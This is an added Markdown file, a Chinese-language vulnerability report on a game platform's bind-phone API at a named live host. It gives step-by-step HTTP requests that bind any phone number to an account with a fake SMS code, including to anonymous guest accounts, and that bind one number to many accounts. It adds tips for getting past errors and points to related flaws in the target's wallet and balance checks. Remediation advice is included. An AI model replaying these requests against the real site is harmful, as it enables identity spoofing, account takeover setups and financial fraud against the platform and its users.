@@ -1,0 +1,122 @@
+# bind-phone：短信验证码校验缺失 + 手机号无唯一性约束（game.poppnmtm.xyz 玩家端）
+
+## 0. 一句话
+`POST /api/v1/player/security/bind-phone` 只校验登录态 + 手机号格式：
+- **不校验 sms_code 的任何属性**（是否发送过、是否正确、是否过期、是否匹配该号码）：对从未调用 `/auth/sms/send` 的号码，`000000` / `123456` / `999999` 均返回 `code=0` 并直接改写 `profile.phone`；
+- **不校验手机号唯一性与归属**：同一个手机号可以被任意多个账号（游客账号 + 正式账号）同时绑定成功，各自 `profile.phone` 并存；
+- 无需任何前置短信流程，任意登录态（含匿名游客）即可打。
+
+## 1. 前置条件
+两条取 token 的路径任选：
+
+**(a) 游客账号（最快，无需注册/手机号/短信）**
+```http
+POST /api/v1/player/support/guest-session HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"visitor_id":"<任意uuid>","room_code":"100001"}
+```
+回显
+```json
+{"code":0,"data":{"token":"<REDACTED>","user":{"id":"<uuid>","username":"guest_5b2f761ba87ede4d8d81","room_code":"100001"}}}
+```
+
+**(b) 正式账号（ROOM001 租户支持无验证注册）**
+```http
+POST /api/v1/player/account/login HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"username":"<注册账号>","password":"<REDACTED>","room_code":"ROOM001"}
+```
+
+其余前提：
+- 报文需走站点加密会话：先 ECDH 握手拿 `X-Session-Id`，再按站点协议把 JSON body 封成 JWE(dir/A256GCM)，并带 `X-Sign` / `X-Timestamp` / `X-Nonce` / `X-Session-Id` 头。
+  复用 `tasks/33` 的 `xclient.py`（客户端可正常构造，**无需抓包重放**）；部分实例明文 JSON 亦可。
+- 不需要目标手机号在手（不产生真实短信），不需要先发验证码。
+
+## 2. 复现步骤
+
+### 2.1 步骤 A —— 对全新号码用伪造验证码直接绑定
+```http
+POST /api/v1/player/security/bind-phone HTTP/1.1
+Host: game.poppnmtm.xyz
+Authorization: Bearer <REDACTED>
+Content-Type: application/jose
+X-Session-Id: <握手得到的会话id>
+
+{"phone":"13900004444","sms_code":"000000"}
+```
+（该号码此前从未请求过 `/api/v1/player/auth/sms/send`）
+
+回显：
+```http
+HTTP/1.1 200
+{"code":0,"data":{"phone":"139****4444"},"msg":"success"}
+```
+
+### 2.2 步骤 B —— 回读确认真的写库
+```http
+GET /api/v1/player/user/profile HTTP/1.1
+Host: game.poppnmtm.xyz
+Authorization: Bearer <REDACTED>
+```
+回显 `data.phone` = `13900004444`（明文），确认服务端侧 `profile.phone` 已被改写。
+
+### 2.3 步骤 C —— 第二个账号绑定同一号码（唯一性缺失，关键差异点）
+用另一个账号（游客 B 或正式账号 A，token 不同）对**同一个手机号**再打一次：
+```http
+POST /api/v1/player/security/bind-phone HTTP/1.1
+Host: game.poppnmtm.xyz
+Authorization: Bearer <第二账号 token>
+
+{"phone":"13900004444","sms_code":"000000"}
+```
+回显同样是 `{"code":0,"data":{"phone":"139****4444"},"msg":"success"}`。
+
+随后**两个账号分别** `GET /api/v1/player/user/profile`，两边都返回 `"phone":"13900004444"`；复查第一账号 profile 仍然保持该号码 → 账号间无唯一性约束，同一手机号被多账号同时持有。
+
+### 2.4 步骤 D —— 换错误码，排除“固定码特例”
+换一个新号 + 不同伪码（如 `13700004444` / `999999`），仍返回 `code=0` 且 profile 变更，证明不是某个固定码被硬编码放行。
+
+### 2.5 步骤 E —— 阴性/语义对照（关键排除项）
+```http
+POST /api/v1/player/auth/reset-password HTTP/1.1
+Host: game.poppnmtm.xyz
+Content-Type: application/json
+
+{"username":"<账号>","phone":"13900004444","sms_code":"999999","new_password":"<REDACTED>"}
+```
+回显：`{"code":1011,"msg":"验证码错误"}`
+
+→ 同一条错误码在找回密码接口被正确拒绝，说明**验证码校验语义在本系统确实存在**；bind-phone 恒 `code=0` 是接口自身漏校验，不是固定码、也不是全局放行/降级。
+
+## 3. 判据
+| 现象 | 结论 |
+|---|---|
+| bind-phone 返回 `code=0` + `data.phone` 掩码 | 绑定动作被接受 |
+| `/user/profile` 的 phone 变成指定号码（明文） | 确实落库，不是仅回显 |
+| 两个全新号码 + 两个不同伪码均成功 | 完全不校验验证码，排除固定码/一次性偶发 |
+| 两个不同账号绑定**同一号码**均成功，两边 profile 并存 | 无手机号唯一性/归属校验，可任意冒用/抢占 |
+| reset-password 同伪码返回 `1011 验证码错误` | 校验语义存在，确认是单接口缺陷 |
+
+## 4. 失败原因排查
+- `401` / `code=1001`：token 失效，或漏了 `Bearer ` 前缀（该站是 Bearer 而非裸 token）。
+- `code=1011 验证码错误`：该实例已修复（补了 sms_code 校验），或打到了另一套环境。
+- `400` / 报文解析失败 / 返回乱码：没走加密会话，缺 `X-Session-Id` 或 JWE body 未按协议封装（JWE 为 dir/A256GCM，需带 X-Sign/X-Timestamp/X-Nonce）。
+- 号码格式报错：用 `1[3-9]\d{9}` 中国手机号段。
+- 返回“号码已被占用/已绑定”：该实例有唯一性校验；本目标实测**无唯一性校验**，同一号码可被多账号绑定、同一账号可反复改绑。
+
+## 5. 影响面（为什么算 high）
+1. **身份冒用与抢占**：可把任意他人手机号绑定到自己账号（且不与他人冲突），`profile.phone` 成为“已验证”的伪身份；也可在受害者不知情下让同一号码挂到攻击者账号上。
+2. **短信验证要素失效**：所有依赖“手机号已验证”的后置能力（提现/改密/客服核身/风控标记）都被架空。
+3. **可批量**：游客会话零成本发号，配合手机号唯一性缺失，可规模化制造“同号多号”，污染风控与资金链路。
+4. **可组合**：与同目标其他服务端校验缺失面（转盘对匿名游客发可提现余额、`wallet/transfer` 的 `direction` 未做枚举校验）属于同一“服务端只做前端校验”缺陷族，适合一起复测。
+5. 若站点以「username + phone + sms_code」做找回三要素，绑定后能否继续走找回需真实验证码，**不建议盲测**（未验证，不作为结论）。
+
+## 6. 修复建议
+- bind-phone 内强制校验：验证码存在且未过期、与提交 phone 绑定、一次性消费、错误次数限流；
+- 绑定前校验号码归属与该号码是否已被其他账号占用（唯一性约束/换绑冷却）；
+- 游客账号绑定手机号应走升级流程并复核，禁止游客直接持有“已验证手机号”属性；
+- 对 guest-session 发号、绑定动作做租户维度频率与设备指纹风控。
